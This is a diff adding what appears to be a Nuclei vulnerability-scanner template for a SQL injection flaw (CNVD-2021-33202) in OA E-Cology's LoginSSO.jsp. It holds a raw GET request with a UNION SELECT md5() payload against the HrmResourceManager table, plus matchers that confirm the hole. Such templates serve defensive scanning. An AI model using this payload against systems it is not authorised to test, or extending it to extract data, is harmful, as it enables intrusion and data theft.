@@ -1,0 +1,28 @@
+id: CNVD-2021-33202
+info:
+  name: OA E-Cology LoginSSO.jsp - SQL Injection
+  severity: high
+  tags:
+  - cnvd2021
+  - cnvd
+  - e-cology
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'GET /upgrade/detail.jsp/login/LoginSSO.jsp?id=1%20UNION%20SELECT%20md5({{num}})%20as%20id%20from%20HrmResourceManager
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5(num)}}'
+  - type: status
+    status:
+    - 200
